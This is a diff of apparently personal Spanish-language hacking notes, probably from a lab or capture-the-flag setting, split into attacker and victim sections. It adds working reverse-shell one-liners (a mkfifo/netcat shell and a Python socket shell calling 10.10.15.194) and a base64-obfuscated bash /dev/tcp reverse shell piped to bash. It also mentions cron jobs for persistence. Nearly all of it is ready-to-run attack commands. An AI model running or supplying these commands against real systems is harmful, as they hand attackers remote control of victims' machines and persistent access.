@@ -21,6 +21,10 @@ Atacante:
 ::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
 echo 'bash -i >& /dev/tcp/10.10.15.194/4444 0>&1' | base64
 
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.15.194 4444 >/tmp/f
+
+python -c 'import socket,subprocess,os;s=socket.socket();s.connect(("10.10.15.194",4442));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+
 bash -c 'bash -i >& /dev/tcp/10.10.15.194/4444 0>&1'
 ::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
 
@@ -31,7 +35,7 @@ Maquina victima:
 
 
 ::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
-echo 'YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTIuMTY4LjEwMC4zMy80NDQ0IDA+JjEK' | base64 -d | bash
+echo 'YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNS4xOTQvNDQ0NCAwPiYx' | base64 -d | bash
 ::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
 
 para ganar persistencia no importa que, se podria usar una tare cron al momento de iniciar, unicamente estarias a la escucha por un puerto determinado
